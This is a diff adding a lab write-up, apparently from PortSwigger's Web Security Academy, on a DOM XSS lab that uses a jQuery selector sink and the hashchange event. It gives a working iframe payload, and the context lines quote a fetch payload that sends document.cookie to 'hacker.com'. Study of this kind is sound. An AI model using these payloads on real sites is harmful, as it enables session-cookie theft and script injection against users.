@@ -131,3 +131,30 @@ Result:
 Real-World Impact:
 
 · Attackers can use payloads like javascript:fetch('https://hacker.com?c='+document.cookie) to steal session cookies when a user clicks the link.
+
+
+## 🧪 Lab 6: DOM XSS in jQuery selector sink using a hashchange event
+
+**Concept:** 
+The application uses the `location.hash` property as a jQuery selector to auto-scroll to a post. When the URL hash changes (`hashchange` event), the JavaScript executes. Because the input is not sanitized, we can inject a payload that triggers the `print()` function.
+
+**Why direct payload failed:** 
+Directly injecting the payload into the URL hash didn't trigger the `hashchange` event correctly in the victim's browser (or the payload was not rendered). 
+
+**Exploitation (Using iframe):**
+We used the Exploit Server to host a malicious `<iframe>` that forces the `hashchange` event.
+
+**Payload Used (in Exploit Server Body):**
+```html
+<iframe src="https://YOUR-LAB-ID.web-security-academy.net/#" onload="this.src+='<img src=x onerror=print()>'"></iframe>
+
+
+Explanation:
+
+1. The <iframe> loads the lab page with an empty hash (#).
+2. The onload event appends the <img src=x onerror=print()> payload to the iframe's src attribute.
+3. This change in the URL hash triggers the hashchange event.
+4. The insecure jQuery selector processes the new hash, attempts to load the image, fails, and executes the print() function via onerror.
+
+Result:
+The lab was solved successfully after delivering the exploit to the victim.
